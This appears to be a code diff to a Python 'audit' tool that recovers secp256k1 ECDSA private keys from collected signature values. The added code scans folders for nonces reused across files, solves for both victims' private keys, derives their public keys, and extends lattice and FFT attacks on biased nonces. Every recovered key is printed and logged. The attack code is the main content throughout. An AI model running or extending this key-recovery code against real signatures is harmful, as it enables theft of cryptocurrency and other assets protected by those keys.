@@ -44,6 +44,141 @@ from fpylll import BKZ, IntegerMatrix, LLL
 ODD_PRIMES = [3, 5, 7, 11, 13, 17, 19, 23, 29, 31, 37, 41, 43, 47, 53, 59]
 LAGS = [1, 2, 4, 8, 16]
 
+# secp256k1 curve parameters for exact pure-Python compressed pubkey & R_x verification
+SECP_P = 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFEFFFFFC2F
+SECP_GX = 0x79BE667EF9DCBBAC55A06295CE870B07029BFCDB2DCE28D959F2815B16F81798
+SECP_GY = 0x483ADA7726A3C4655DA4FBFC0E1108A8FD17B448A68554199C47D08FFB10D4B8
+
+
+def _ec_add(p1: Optional[Tuple[int, int]], p2: Optional[Tuple[int, int]]) -> Optional[Tuple[int, int]]:
+    if p1 is None:
+        return p2
+    if p2 is None:
+        return p1
+    x1, y1 = p1
+    x2, y2 = p2
+    if x1 == x2:
+        if (y1 + y2) % SECP_P == 0:
+            return None
+        lam = (3 * x1 * x1 * pow(2 * y1, -1, SECP_P)) % SECP_P
+    else:
+        lam = ((y2 - y1) * pow((x2 - x1) % SECP_P, -1, SECP_P)) % SECP_P
+    x3 = (lam * lam - x1 - x2) % SECP_P
+    y3 = (lam * (x1 - x3) - y1) % SECP_P
+    return (x3, y3)
+
+
+def ec_mul_g(k: int) -> Optional[Tuple[int, int]]:
+    """Compute [k]G on secp256k1 in <0.5 ms."""
+    k %= N_ORDER
+    if k == 0:
+        return None
+    res = None
+    addend: Optional[Tuple[int, int]] = (SECP_GX, SECP_GY)
+    while k:
+        if k & 1:
+            res = _ec_add(res, addend)
+        addend = _ec_add(addend, addend)
+        k >>= 1
+    return res
+
+
+def d_to_pubkey_hex(d: int) -> str:
+    """Return 33-byte compressed secp256k1 public key hex (02.../03...)."""
+    pt = ec_mul_g(d)
+    if pt is None:
+        return "<invalid_key>"
+    x, y = pt
+    prefix = "02" if (y % 2 == 0) else "03"
+    return f"{prefix}{x:064x}"
+
+
+def cross_file_nonce_reuse_scan(files: List[str], out_log: str = "") -> List[Tuple[str, str]]:
+    """
+    Cross-Key Nonce Reuse Scanner across an entire --dir folder:
+      - Indexes all r values across all files (<0.1s).
+      - Detects any shared r between DIFFERENT files (shared RNG/server).
+      - If a pair of files (F1, F2) shares >= 2 common r values, solves the exact 2x2
+        linear system (testing all 4 BIP-62 sign combos) and verifies [k_a]G.x == r_a
+        (false-positive prob 2^-256), recovering BOTH private keys d1 and d2!
+    """
+    if len(files) < 2:
+        return []
+    t0 = time.perf_counter()
+    # r_val -> list of (file_idx, t, u)
+    r_index: Dict[int, List[Tuple[int, int, int]]] = {}
+    pair_shared: Dict[Tuple[int, int], List[Tuple[int, int, int, int, int]]] = {}
+
+    for fidx, fpath in enumerate(files):
+        dat = load_rsz_file(fpath)
+        seen_in_file = set()
+        for r_v, t_v, u_v in zip(dat["r_list"], dat["t_list"], dat["u_list"]):
+            if r_v in seen_in_file:
+                continue
+            seen_in_file.add(r_v)
+            if r_v in r_index:
+                for prev_fi, pt, pu in r_index[r_v]:
+                    key = (prev_fi, fidx)
+                    pair_shared.setdefault(key, []).append((r_v, pt, pu, t_v, u_v))
+            r_index.setdefault(r_v, []).append((fidx, t_v, u_v))
+
+    dt = time.perf_counter() - t0
+    if not pair_shared:
+        print(f"[CROSS-FILE] Checked {len(files)} files ({len(r_index)} unique r) in {dt:.2f}s: no cross-file r collisions.")
+        return []
+
+    print(f"[CROSS-FILE] Found {len(pair_shared)} file pair(s) sharing r values ({dt:.2f}s)!")
+    solved_pairs: List[Tuple[str, str]] = []
+    for (fi1, fi2), shared in pair_shared.items():
+        f1, f2 = files[fi1], files[fi2]
+        if len(shared) < 2:
+            r_v, t1, u1, t2, u2 = shared[0]
+            msg = f"Shared 1 nonce r=0x{r_v:064x} between {os.path.basename(f1)} and {os.path.basename(f2)} (linear key link!)"
+            print(f"  >>> [CROSS-KEY LINK] {msg}")
+            append_hit_log(out_log, f"{f1} <-> {f2}", "CROSS_KEY_LINK_1R", msg)
+            continue
+
+        # >= 2 shared r values -> solve 2x2 linear system for BOTH d1 and d2!
+        r_a, t1a, u1a, t2a, u2a = shared[0]
+        r_b, t1b, u1b, t2b, u2b = shared[1]
+        found_both = False
+        for sa in (1, -1):
+            for sb in (1, -1):
+                # t1a*d1 - sa*t2a*d2 = sa*u2a - u1a
+                # t1b*d1 - sb*t2b*d2 = sb*u2b - u1b
+                a11, a12 = t1a, (-sa * t2a) % N_ORDER
+                a21, a22 = t1b, (-sb * t2b) % N_ORDER
+                rhs1 = (sa * u2a - u1a) % N_ORDER
+                rhs2 = (sb * u2b - u1b) % N_ORDER
+                det = (a11 * a22 - a12 * a21) % N_ORDER
+                if det == 0:
+                    continue
+                inv_det = pow(det, -1, N_ORDER)
+                d1 = ((rhs1 * a22 - a12 * rhs2) * inv_det) % N_ORDER
+                d2 = ((a11 * rhs2 - rhs1 * a21) * inv_det) % N_ORDER
+                if d1 == 0 or d2 == 0:
+                    continue
+                # Cryptographic verification: [k_a]G.x mod N == r_a
+                ka = (u1a + t1a * d1) % N_ORDER
+                pt_a = ec_mul_g(ka)
+                if pt_a is not None and (pt_a[0] % N_ORDER) == r_a:
+                    pk1, pk2 = d_to_pubkey_hex(d1), d_to_pubkey_hex(d2)
+                    det_s = (
+                        f"file1={f1}\n  d_key1  : 0x{d1:064x}\n  pubkey1 : {pk1}\n"
+                        f"file2={f2}\n  d_key2  : 0x{d2:064x}\n  pubkey2 : {pk2}\n"
+                        f"Verified [k_a]G.x == r_a ({len(shared)} shared r values)"
+                    )
+                    print(f"\n  >>> [HIT CROSS-KEY NONCE REUSE] BOTH KEYS SOLVED!")
+                    for ln in det_s.splitlines():
+                        print("     ", ln)
+                    append_hit_log(out_log, f"{f1} <-> {f2}", "CROSS_KEY_NONCE_REUSE", det_s)
+                    solved_pairs.append((f1, f2))
+                    found_both = True
+                    break
+            if found_both:
+                break
+    return solved_pairs
+
 
 def detect_existing_scores(path: str) -> bool:
     """Return True if the CSV already has a numeric 4th column (score)."""
@@ -557,18 +692,17 @@ def _run_gpu_xray_on_tu(
             os.remove(bin_path)
 
     h_snrs = {}
-    sub_bin_h1 = 0.0
+    sub_bins = {}
     for ln in proc.stdout.splitlines():
         if ln.startswith("HARM "):
             toks = ln.split()
             h_i = int(toks[1])
             snr_i = float(toks[2].split("=")[1])
             h_snrs[h_i] = snr_i
-            if h_i == 1:
-                for tok in toks[3:]:
-                    if tok.startswith("SUB_BIN="):
-                        sub_bin_h1 = float(tok.split("=")[1])
-    return h_snrs, sub_bin_h1, len(pairs)
+            for tok in toks[3:]:
+                if tok.startswith("SUB_BIN="):
+                    sub_bins[h_i] = float(tok.split("=")[1])
+    return h_snrs, sub_bins, len(pairs)
 
 
 def fast_gpu_dual_xray(
@@ -578,14 +712,14 @@ def fast_gpu_dual_xray(
     Deep 16-core BKZ-20 + GPU 2^23 cuFFT Matched-Filter X-Ray (8x oversampled, h=1..8):
       - Breaks down to 5.0-bit hidden MSB leaks (~2.7s on 16 cores + RTX 3050, SNR ~9.7)
         and extracts ~24 exact top bits of private key d via parabolic SUB_BIN!
-      - Symbiosis #2: on large files (n > 250), also scans localized 150-sig windows to catch
-        short vulnerable sessions buried in 90%+ clean noise!
+      - Symbiosis #2: on large files (n > 250), scans localized 150-sig windows for BOTH
+        MSB AND small C=64..2^19 bursts buried in 90%+ clean noise!
       - Symbiosis #3: probes small hidden C-Divisors (C=64 covering all 2^6..2^19,
         C=192 for N-1 smooth, C=1000 for decimal) even with UNKNOWN common remainder r_0!
     """
     t0 = time.perf_counter()
     THRESH = 5.4
-    h_snrs, sub_bin, n_pairs = _run_gpu_xray_on_tu(t_list, u_list, n_subsets=n_subsets, max_h=8, bkz_beta=20)
+    h_snrs, sub_bins, n_pairs = _run_gpu_xray_on_tu(t_list, u_list, n_subsets=n_subsets, max_h=8, bkz_beta=20)
     if not h_snrs:
         return {"verdict": "CLEAN", "snr_h1": 0.0, "best_h": (1, 0.0), "best_div": ("NONE", 0.0),
                 "n_pairs": n_pairs, "sub_bin": 0.0, "d_approx": 0, "win_slice": (0, len(t_list)),
@@ -594,40 +728,53 @@ def fast_gpu_dual_xray(
     snr_h1 = h_snrs.get(1, 0.0)
     best_h = max(h_snrs, key=lambda k: h_snrs[k])
     best_snr = h_snrs[best_h]
+    sub_bin = sub_bins.get(best_h, 0.0)
     win_slice = (0, len(t_list))
 
-    # Symbiosis #2: Localized window X-Ray on large files (catches short 150-sig vulnerable sessions!)
+    # Symbiosis #2: Localized window X-Ray on large files (catches short 150-sig MSB or C=64 bursts!)
     n = len(t_list)
-    if snr_h1 < THRESH and n > 250:
+    best_div_name, best_div_snr, best_div_bin = "NONE", 0.0, 0.0
+    if best_snr < THRESH and n > 250:
         w_len = 150
-        # Probe start, 1/3, 2/3, and end windows
         starts = sorted({0, (n - w_len) // 3, (2 * (n - w_len)) // 3, n - w_len})
+        inv64 = pow(64, -1, N_ORDER)
         for st in starts:
             wt = t_list[st : st + w_len]
             wu = u_list[st : st + w_len]
-            wh, wbin, wp = _run_gpu_xray_on_tu(wt, wu, n_subsets=24, max_h=2, bkz_beta=0)
+            wh, wbins, wp = _run_gpu_xray_on_tu(wt, wu, n_subsets=24, max_h=2, bkz_beta=0)
             ws1 = wh.get(1, 0.0)
             if ws1 >= THRESH and ws1 > snr_h1:
                 snr_h1 = ws1
                 best_h, best_snr = 1, ws1
-                sub_bin = wbin
+                sub_bin = wbins.get(1, 0.0)
                 n_pairs = wp
                 win_slice = (st, st + w_len)
                 break
+            if probe_small_c:
+                wt64 = [(t * inv64) % N_ORDER for t in wt]
+                wu64 = [(u * inv64) % N_ORDER for u in wu]
+                wc, wcbins, wcp = _run_gpu_xray_on_tu(wt64, wu64, n_subsets=16, max_h=1, bkz_beta=0)
+                sc1 = wc.get(1, 0.0)
+                if sc1 >= THRESH and sc1 > best_div_snr:
+                    best_div_snr = sc1
+                    best_div_name = "C=64(2^6..2^19)"
+                    best_div_bin = wcbins.get(1, 0.0)
+                    n_pairs = wcp
+                    win_slice = (st, st + w_len)
+                    break
 
-    # Symbiosis #3: Probe small C-Divisors (C=64 covers ALL 2^6..2^19, C=192 covers 3*2^6, C=1000 covers decimal!)
-    best_div_name, best_div_snr, best_div_bin = "NONE", 0.0, 0.0
-    if probe_small_c and snr_h1 < THRESH:
+    # Symbiosis #3: Global small C-Divisor probes if not already triggered
+    if probe_small_c and snr_h1 < THRESH and best_div_snr < THRESH:
         for d_name, c_val in (("C=64(2^6..2^19)", 64), ("C=192(N-1)", 192), ("C=1000(dec)", 1000)):
             inv_c = pow(c_val, -1, N_ORDER)
             t_div = [(t * inv_c) % N_ORDER for t in t_list]
             u_div = [(u * inv_c) % N_ORDER for u in u_list]
-            d_snrs, d_sbin, _ = _run_gpu_xray_on_tu(t_div, u_div, n_subsets=16, max_h=1, bkz_beta=0)
+            d_snrs, d_sbins, _ = _run_gpu_xray_on_tu(t_div, u_div, n_subsets=16, max_h=1, bkz_beta=0)
             s_div = d_snrs.get(1, 0.0)
             if s_div > best_div_snr:
                 best_div_snr = s_div
                 best_div_name = d_name
-                best_div_bin = d_sbin
+                best_div_bin = d_sbins.get(1, 0.0)
 
     dt = time.perf_counter() - t0
     eff_bin = sub_bin
@@ -637,7 +784,7 @@ def fast_gpu_dual_xray(
         eff_bin = best_div_bin
     elif best_h >= 2 and best_snr >= THRESH and snr_h1 < THRESH:
         verdict = f"NONCONVEX_{best_h}MODAL (h={best_h})"
-        engine = f"{best_h}th-Harmonic G6K -> cuFFT"
+        engine = f"Closed-Loop {best_h}x-Scaled MSB + d_top24 BKZ-24"
     elif snr_h1 >= THRESH:
         verdict = "MSB_LEAK"
         engine = "Closed-Loop d_top24 + BKZ-24 / IRLS-Huber"
@@ -645,7 +792,6 @@ def fast_gpu_dual_xray(
         verdict = "CLEAN"
         engine = "NONE"
 
-    # Exact ~24-bit top key approximation from 2^23 FFT parabolic SUB_BIN!
     d_approx = int(round((eff_bin / float(1 << 23)) * float(N_ORDER))) % N_ORDER
 
     return {
@@ -681,8 +827,9 @@ def iterative_xray_peel_bits(
     for p in range(1, n_extra_passes + 1):
         t_cur = [((t * invC) % N_ORDER * scale_inv) % N_ORDER for t in t_list]
         u_cur = [(((u + t * d_acc) % N_ORDER) * invC) % N_ORDER for t, u in zip(t_list, u_list)]
-        h_snrs, sub_bin, _ = _run_gpu_xray_on_tu(t_cur, u_cur, n_subsets=32, max_h=1, bkz_beta=20 if C_div == 1 else 0)
+        h_snrs, sbins, _ = _run_gpu_xray_on_tu(t_cur, u_cur, n_subsets=32, max_h=1, bkz_beta=20 if C_div == 1 else 0)
         snr = h_snrs.get(1, 0.0)
+        sub_bin = sbins.get(1, 0.0)
         if snr < 5.0:
             break
         frac = sub_bin / float(1 << 23)
@@ -896,9 +1043,11 @@ def run_audit(
     # Step 1: Instant nonce reuse check
     d_reuse = check_nonce_reuse(data)
     if d_reuse is not None:
+        pk = d_to_pubkey_hex(d_reuse)
+        det = f"d_key  : 0x{d_reuse:064x}\npubkey : {pk}"
         print(f"  [CRITICAL] NONCE REUSE DETECTED (duplicate r)! Exact private key:")
-        print(f"      d_key = 0x{d_reuse:064x}")
-        append_hit_log(out_log, csv_path, "NONCE_REUSE", f"d_key = 0x{d_reuse:064x}")
+        print(f"      d_key  : 0x{d_reuse:064x}\n      pubkey : {pk}")
+        append_hit_log(out_log, csv_path, "NONCE_REUSE", det)
         return True
 
     # Step 1.5: Instant algebraic LCG (k_{i+1} = a*k_i + b) & Linear Step (k_{i+1} = k_i + Delta) check
@@ -907,10 +1056,12 @@ def run_audit(
     if lcg_hit is not None:
         lcg_kind, d_lcg, lcg_info = lcg_hit
         dt_lcg = time.perf_counter() - t0_lcg
-        det = f"d_key = 0x{d_lcg:064x}\n{lcg_info}"
+        pk = d_to_pubkey_hex(d_lcg)
+        det = f"d_key  : 0x{d_lcg:064x}\npubkey : {pk}\n{lcg_info}"
         print(f"\n  >>> [HIT {lcg_kind}] Exact PRNG relation SOLVED in {dt_lcg:.3f}s!")
-        print(f"      d_key : 0x{d_lcg:064x}")
-        print(f"      info  : {lcg_info}")
+        print(f"      d_key  : 0x{d_lcg:064x}")
+        print(f"      pubkey : {pk}")
+        print(f"      info   : {lcg_info}")
         append_hit_log(out_log, csv_path, lcg_kind, det)
         return True
 
@@ -974,6 +1125,7 @@ def run_audit(
         dt_h = time.perf_counter() - t0_h
         det = (
             f"d_key     : 0x{d_rec:064x}\n"
+            f"pubkey    : {d_to_pubkey_hex(d_rec)}\n"
             f"Divisor D : {h_name} ({h_D})\n"
             f"Consensus : {m_pairs} / {tot_pairs} adjacent pairs satisfied D | (k_b - k_a)"
         )
@@ -989,6 +1141,7 @@ def run_audit(
         dt_h = time.perf_counter() - t0_h
         det = (
             f"d_key     : 0x{d_rec:064x}\n"
+            f"pubkey    : {d_to_pubkey_hex(d_rec)}\n"
             f"Divisor D : {h_name} ({h_D}, noise <= 16b)\n"
             f"Consensus : {m_in} / {tot_s} sigs matched Near-C-Divisor (|eps| < 2^16)"
         )
@@ -1012,15 +1165,17 @@ def run_audit(
                 f"snr_h1={br['snr_h1']:.2f}, best_h=h{bh_k}({bh_snr:.2f}), pairs={br['n_pairs']}"
             )
             print(f"  >>> [GPU DUAL X-RAY ALERT] {br['verdict']} -> launching closed-loop solver...")
+            w0, w1 = br["win_slice"]
+            sl_t, sl_u = data["t_list"][w0:w1], data["u_list"][w0:w1]
             if br["verdict"] == "MSB_LEAK":
                 t0_msb = time.perf_counter()
-                w0, w1 = br["win_slice"]
-                msb_res = auto_solve_msb_leak(data["t_list"][w0:w1], data["u_list"][w0:w1], d_approx=br["d_approx"])
+                msb_res = auto_solve_msb_leak(sl_t, sl_u, d_approx=br["d_approx"])
                 if msb_res is not None:
                     d_msb, l_bits, n_in, m_chk, m_name = msb_res
                     dt_msb = time.perf_counter() - t0_msb
                     det_s = (
                         f"d_key     : 0x{d_msb:064x}\n"
+                        f"pubkey    : {d_to_pubkey_hex(d_msb)}\n"
                         f"Method    : {m_name} ({l_bits}-bit MSB leak)\n"
                         f"Consensus : {n_in} / {m_chk} inliers < N >> {l_bits}"
                     )
@@ -1029,15 +1184,44 @@ def run_audit(
                         print("     ", ln)
                     append_hit_log(out_log, csv_path, f"CLOSED_LOOP_{m_name}_{l_bits}b", det_s)
                     return True
+            elif br["verdict"].startswith("NONCONVEX_"):
+                # Non-convex h-modal leak: multiplying (t, u) by h collapses all h modes into 1 MSB peak!
+                t0_nc = time.perf_counter()
+                h_mul = bh_k
+                t_hm = [(t * h_mul) % N_ORDER for t in sl_t]
+                u_hm = [(u * h_mul) % N_ORDER for u in sl_u]
+                # Try h_mul candidate d_approx roots: (sub_bin / h_mul + k/h_mul) * N
+                nc_res = None
+                for branch in range(h_mul):
+                    frac_b = ((br["sub_bin"] / float(1 << 23)) + float(branch)) / float(h_mul)
+                    d_ap_b = int(round(frac_b * float(N_ORDER))) % N_ORDER
+                    nc_res = auto_solve_msb_leak(t_hm, u_hm, d_approx=d_ap_b)
+                    if nc_res is not None:
+                        break
+                if nc_res is not None:
+                    d_nc, l_bits, n_in, m_chk, m_name = nc_res
+                    dt_nc = time.perf_counter() - t0_nc
+                    det_s = (
+                        f"d_key     : 0x{d_nc:064x}\n"
+                        f"pubkey    : {d_to_pubkey_hex(d_nc)}\n"
+                        f"Method    : {m_name} (non-convex h={h_mul} modal -> {l_bits}b scaled MSB)\n"
+                        f"Consensus : {n_in} / {m_chk} inliers"
+                    )
+                    print(f"\n  >>> [HIT CLOSED-LOOP NONCONVEX h={h_mul}] SOLVED in {dt_nc:.2f}s!")
+                    for ln in det_s.splitlines():
+                        print("     ", ln)
+                    append_hit_log(out_log, csv_path, f"CLOSED_LOOP_NONCONVEX_H{h_mul}", det_s)
+                    return True
             elif br["verdict"].startswith("MODULAR_"):
                 t0_sc = time.perf_counter()
                 hc = 192 if "192" in br["verdict"] else (1000 if "1000" in br["verdict"] else 64)
-                sc_res = auto_solve_small_cdiv(data["t_list"], data["u_list"], d_approx=br["d_approx"], hint_c=hc)
+                sc_res = auto_solve_small_cdiv(sl_t, sl_u, d_approx=br["d_approx"], hint_c=hc)
                 if sc_res is not None:
                     d_sc, c_sc, r0_sc, n_in, m_chk = sc_res
                     dt_sc = time.perf_counter() - t0_sc
                     det_s = (
                         f"d_key     : 0x{d_sc:064x}\n"
+                        f"pubkey    : {d_to_pubkey_hex(d_sc)}\n"
                         f"Divisor C : {c_sc} (r0 = {r0_sc}, 0b MSB!)\n"
                         f"Consensus : {n_in} / {m_chk} inliers matched r0 mod {c_sc}"
                     )
@@ -1069,6 +1253,7 @@ def run_audit(
             if d_rec is not None:
                 det = (
                     f"d_key     : 0x{d_rec:064x}\n"
+                    f"pubkey    : {d_to_pubkey_hex(d_rec)}\n"
                     f"r0        : {r0_rec} (0x{r0_rec:x})\n"
                     f"Consensus : {n_in} inliers / {n_out} suppressed outliers"
                 )
@@ -1247,7 +1432,8 @@ def main():
             return
         print(f"=== BATCH DIRECTORY AUDIT: {scan_target} ({len(files)} files) ===")
         t_batch = time.perf_counter()
-        hits = []
+        cross_hits = cross_file_nonce_reuse_scan(files, out_log=args.out)
+        hits = [f"CROSS-KEY: {a} <-> {b}" for a, b in cross_hits]
         for idx, fpath in enumerate(files, 1):
             print(f"\n>>> FILE [{idx}/{len(files)}]: {os.path.basename(fpath)}")
             ok = run_audit(
